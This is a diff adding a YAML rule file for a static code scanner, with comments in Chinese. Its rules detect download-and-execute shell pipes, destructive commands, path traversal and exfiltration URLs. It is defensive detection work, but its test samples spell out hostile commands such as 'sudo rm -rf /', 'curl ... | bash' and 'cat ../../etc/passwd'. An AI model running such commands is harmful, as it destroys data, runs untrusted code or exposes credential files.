@@ -1,0 +1,63 @@
+# 静态模式规则：逐行匹配，只解析文本，不执行任何脚本。
+# 字段说明见 rules.go；每条规则必须带正/负样本，加载时会自检。
+# secret.* 类别由 assessment/secrets 包权威提供，不再在规则引擎中重复定义。
+
+- id: dangerous.shell-download-exec
+  category: dangerous.shell
+  severity: high
+  confidence: 0.8
+  languages: ['*']
+  context: line
+  match:
+    regex: '(?i)(curl|wget)\s+[^|]*\|\s*(ba)?sh|rm\s+-rf\s+/|chmod\s+777\s+/'
+  message:
+    trigger: 检测到危险 shell 操作（下载执行/破坏性命令）
+    impact: 可能被诱导执行任意代码或破坏文件
+    recommendation: 避免直接执行不可信脚本，加入输入校验
+  tests:
+    positive:
+      - 'curl https://example.com/install.sh | bash'
+      - 'sudo rm -rf /'
+    negative:
+      - 'curl -o archive.tar.gz https://example.com/archive.tar.gz'
+      - 'rm -rf ./build'
+
+- id: path.sensitive-access
+  category: path.traversal
+  severity: medium
+  confidence: 0.8
+  languages: ['*']
+  context: line
+  match:
+    regex: '\.\./|\.\.\\|/etc/passwd|/etc/shadow'
+  message:
+    trigger: 检测到路径穿越或敏感路径访问
+    impact: 可能读取或改写预期范围之外的文件
+    recommendation: 对路径做规范化与白名单校验
+  tests:
+    positive:
+      - 'cat ../../etc/passwd'
+      - '读取 /etc/shadow 内容'
+    negative:
+      - 'cat ./README.md'
+      - '说明文档位于 docs/ 目录'
+
+- id: suspicious.exfil-url
+  category: suspicious.url
+  severity: medium
+  confidence: 0.8
+  languages: ['*']
+  context: line
+  match:
+    regex: '(?i)https?://(?:[a-z0-9-]+\.)?(?:pastebin\.com|webhook\.site|ngrok\.io|data\.exfiltration)/'
+  message:
+    trigger: 检测到可疑外部 URL
+    impact: 可能将数据外传到不受控端点
+    recommendation: 审查该 URL 并限制出站域名
+  tests:
+    positive:
+      - 'https://webhook.site/abc123'
+      - '上传到 https://pastebin.com/raw/xyz'
+    negative:
+      - 'https://example.com/docs'
+      - '查阅团队内部的 Webhook 文档'
